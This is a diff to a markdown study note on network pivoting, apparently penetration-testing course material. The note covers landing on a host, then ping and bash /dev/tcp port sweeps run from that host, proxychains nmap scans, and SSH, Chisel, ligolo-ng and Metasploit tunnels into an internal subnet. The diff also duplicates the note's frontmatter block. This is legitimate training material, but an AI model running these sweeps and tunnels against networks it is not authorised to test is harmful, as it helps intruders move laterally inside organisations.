@@ -3,6 +3,15 @@ aliases:
   - pivoting
   - 08-PIVOTING
 ---
+---
+
+aliases:
+
+- pivoting
+- 08-PIVOTING
+
+---
+
 # 08 — Pivoting
 
 Related: [[nmap]]
@@ -13,7 +22,7 @@ Related: [[nmap]]
 
 ## 1. The core idea (read this first)
 
-When you break into a company, the first box you land on is usually the one facing the internet — a web server, a VPN box, something exposed. It's rarely the prize. The prize (file servers, databases, domain controllers) sits **inside**, on a private network that has no route to the outside world.
+When you break into a company, the first box you land on is usually the one facing the internet — a DMZ, a web server, a VPN box, something exposed. It's rarely the prize. The prize (file servers, databases, domain controllers) sits **inside**, on a private network that has no route to the outside world.
 
 Here's the key insight: the box you compromised often sits on **two networks at once**.
 
@@ -103,9 +112,70 @@ for i in $(seq 1 254); do ping -c1 -W1 10.10.10.$i | grep -q "64 bytes" && echo 
 
 - `-c1` = send one ping, `-W1` = wait max 1 second. Keeps it fast.
 - This runs one host at a time so the output stays readable. That's fine for a /24.
-- **Run this ON THE PIVOT, not through a SOCKS proxy.** Ping is ICMP, and SOCKS carries only TCP (see 4b), so a ping sweep can't travel through your tunnel. Do host discovery from the compromised host's own shell; only do TCP port scans through the tunnel later.
+- **Run this ON THE PIVOT, not through a SOCKS proxy.** Ping is ICMP, and SOCKS carries only TCP (see 4b), so a ping sweep can't travel through your tunnel.
 
-At the end of this step you should have a **list of live internal IPs** you want to attack. Now you build the bridge to reach them.
+### Black box: your starting nmap scan
+
+You don't know how many hosts there are, so once the tunnel is up (Section 4a and 4b), scan the whole `/24` with one list of common ports. Change `10.10.10` to the subnet you found with `ip a`.
+
+```bash
+# Pass 1: find hosts and common ports
+proxychains -q nmap -sT -Pn -n -p 21,22,80,88,135,389,443,445,1433,3306,3389,5985,8080 --open 10.10.10.0/24 -oN internal.txt
+```
+
+|Part|Meaning|
+|---|---|
+|`-q` (proxychains)|Hide the chain messages|
+|`-sT`|Full TCP connect, the scan type that works through SOCKS|
+|`-Pn`|Don't ping first|
+|`-n`|No DNS lookups|
+|`--open`|Show open ports only|
+|`-oN`|Save the output to a file|
+
+```bash
+# Pass 2: versions and default scripts, one host at a time, only its open ports
+proxychains -q nmap -sT -Pn -n -sV -sC -p <open-ports> <IP> -oN <IP>-services.txt
+
+# Pass 3: wider check, especially if a host looks too quiet
+proxychains -q nmap -sT -Pn -n --top-ports 1000 --open <IP> -oN <IP>-top1000.txt
+```
+
+- Pass 1 includes the pivot's internal IP if it falls in the range. Skip it with `--exclude <pivot-internal-IP>`.
+- A host with none of these ports open won't be listed. If you expect more hosts, run pass 1 again with other ports.
+- Too slow? Lower `tcp_connect_time_out` and `tcp_read_time_out` in `/etc/proxychains4.conf` (on a slow link this can miss ports), or use ligolo-ng (Section 4f) and drop `proxychains`.
+
+### Ping found nothing? Sweep TCP ports instead
+
+Hosts often block ping (Windows firewalls especially), so **silence does not mean the subnet is empty**. You have two options.
+
+**Option A: from the pivot** (bash only, no tunnel, usually fast)
+
+```bash
+for i in $(seq 1 254); do
+  for p in 22 80 88 135 139 389 445 3389 5985; do
+    (timeout 1 bash -c "</dev/tcp/10.10.10.$i/$p" 2>/dev/null && echo "10.10.10.$i:$p open") &
+  done
+  (( i % 25 == 0 )) && wait
+done; wait
+```
+
+Each line reads `IP:port open`. Lines arrive in random order, so group them by IP.
+
+**Option B: from your box through the tunnel** (do Section 4a and 4b first)
+
+Run pass 1 of the black-box starting scan above. A whole `/24` through proxychains is slow, because every unused address has to time out. `channel N: open failed: connect failed: No route to host` in the SSH terminal just means nothing answered at an address. `ssh -q -N -D 1080 user@host` keeps those messages quiet.
+
+In the results, `Nmap scan report for <IP>` is the host and the lines under it are its open ports.
+
+|Open ports|Likely host|
+|---|---|
+|88, 389, 445|Domain controller|
+|135, 445, 3389 or 5985|Windows host|
+|22 only|Probably Linux|
+
+Neither option sees a host with all the listed ports closed. Add more ports if something seems to be missing.
+
+At the end of discovery you should have a **list of live internal IPs** (excluding the pivot's own).
 
 ---
 
@@ -195,7 +265,6 @@ Think: _"Open a magic port 1080 on me; anything sent there gets routed out throu
 > **Keep this tunnel alive.** The proxy exists only while the SSH session is open — close that terminal and every `proxychains` command instantly breaks. Two ways to manage it:
 > 
 > - Leave the interactive session open in its own terminal and run tools in a second terminal. Simple, and you also get a shell on the pivot.
->     
 > - Or background it cleanly so it can't be closed by accident:
 >     
 >     ```bash
@@ -228,6 +297,8 @@ socks5  127.0.0.1  1080
 ```
 
 (`127.0.0.1 1080` = the SOCKS proxy you opened with `ssh -D 1080` or Chisel. This is a _config line_ that lives in the file — it is NOT a command you type at the shell.)
+
+> **Comment out any other proxy line.** The default config usually ends with `socks4 127.0.0.1 9050`. With `strict_chain`, that dead entry breaks every connection. Put a `#` in front of it.
 
 **Then just prefix any tool with `proxychains`:**
 
@@ -427,7 +498,6 @@ This is the Meterpreter equivalent of `ssh -L`.
 Once the forward is up, `127.0.0.1:<local-port>` on your Kali _is_ the internal service. Now:
 
 1. **Decide where you'll run your tools.** The forward lives with the session and works whether you stay at `meterpreter >` or `background` to `msf6 >` — as long as the session is alive. To use your **own Kali tools** (curl, browser, nmap, smbclient), either open a **second terminal**, or `background` the session so you're free. To use only Metasploit modules, you don't even need the forward — `set RHOSTS` + the autoroute already covers those.
-    
 2. **Point Kali tools at `127.0.0.1:<local-port>` — no proxychains.** Because this is a real local port, tools work normally (unlike SOCKS):
     
     ```bash
@@ -455,7 +525,6 @@ Once the forward is up, `127.0.0.1:<local-port>` on your Kali _is_ the internal 
     > **When portfwd is the wrong tool:** it's great for one or two TCP services (web, RDP, a DB). For anything where the client is fussy about the real port (SMB) or where you want to scan/attack the _whole_ subnet, use **autoroute + socks_proxy** (Step 4) or **ligolo-ng** (4f) instead — one route covers every host and port.
     
 4. **Feed what you find back into the loop.** Enumerate the forwarded service, grab creds/versions, and if it's a foothold, exploit it — then run `ip a` on _that_ new box and pivot deeper (Section 6 double-pivot).
-    
 
 #### Metasploit pivot — quick recipe (with prompts marked)
 
@@ -566,13 +635,21 @@ If something authenticates, that's your next foothold — and you start this who
 
 ## 7. The whole workflow, start to finish
 
-1. **Land** on a host (you already did the exploiting).
-2. **`ip a`** → spot an interface on a network you couldn't reach before. Note which NIC faces the internal net — that's the source IP internal hosts will trust.
-3. **Ping sweep** that new network _from the pivot_ → get a list of live internal hosts. Resolve any internal names to IPs here too (`getent hosts`).
-4. **Build a tunnel** (`ssh -D` / Chisel + proxychains for general use; ligolo-ng for heavy work; autoroute/portfwd if you have a Meterpreter session). **Verify it's listening** (`ss -tlnp | grep 1080`).
-5. **Enumerate** the internal hosts through the tunnel (`proxychains nmap -sT -Pn ...`), **targeting by IP** to avoid DNS mangling.
-6. **Attack** the interesting service you find, OR **reuse credentials** you already have.
-7. **Repeat** from step 2 on each new host you own — pivot deeper (double pivot).
+1. **Land** on a host.
+2. **`ip a`**: is there a second network? If not, stop, there's nothing to pivot to.
+3. **Passive clues** on the pivot: `ip neigh`, `cat /etc/hosts`, shell history.
+4. **Ping sweep** from the pivot.
+    - Hosts found: note them, but others may be blocking ping.
+    - Nothing found: run the **TCP sweep** (Section 3, Option A).
+5. **Build the tunnel** (`ssh -D` if you have SSH, otherwise see Section 5) and **verify** it: `ss -tlnp | grep 1080`.
+6. **Scan** through the tunnel, by IP, with the black-box starting scan (Section 3).
+7. **Identify** each host from its open ports.
+8. **Reuse credentials** or attack a service.
+9. **Repeat** from step 2 on each new host you own.
+
+```
+ip a -> clues -> ping -> (nothing?) TCP sweep -> tunnel -> scan -> creds -> repeat
+```
 
 ---
 
@@ -587,6 +664,9 @@ If something authenticates, that's your next foothold — and you start this who
 ip a ; hostname -I ; arp -a ; ip neigh ; cat /etc/hosts
 getent hosts <internal-name>                  # resolve internal name → IP (do this on the pivot)
 for i in $(seq 1 254); do ping -c1 -W1 10.10.10.$i | grep -q "64 bytes" && echo "10.10.10.$i up"; done
+
+# If ping finds nothing (ON THE PIVOT)
+for i in $(seq 1 254); do for p in 22 88 445 3389 5985; do (timeout 1 bash -c "</dev/tcp/10.10.10.$i/$p" 2>/dev/null && echo "10.10.10.$i:$p open") & done; (( i % 25 == 0 )) && wait; done; wait
 
 # Tunnel (pick one)
 # --- Metasploit, if you have a meterpreter session (fastest) ---
@@ -605,6 +685,9 @@ socat TCP-LISTEN:8080,fork TCP:10.10.10.5:80  # simple single-port relay (run on
 sudo ip link set ligolo up ; ./proxy -selfcert          # (after: ip tuntap add ... mode tun ligolo)
 ./agent -connect <my-ip>:11601 -ignore-cert             # on target ; then 'session' in proxy console
 sudo ip route add 10.10.10.0/24 dev ligolo              # now use any tool against 10.10.10.x directly
+
+# Black box: first scan through the tunnel (whole /24, common ports)
+proxychains -q nmap -sT -Pn -n -p 21,22,80,88,135,389,443,445,1433,3306,3389,5985,8080 --open 10.10.10.0/24 -oN internal.txt
 
 # Verify the SOCKS proxy is actually up
 ss -tlnp | grep 1080
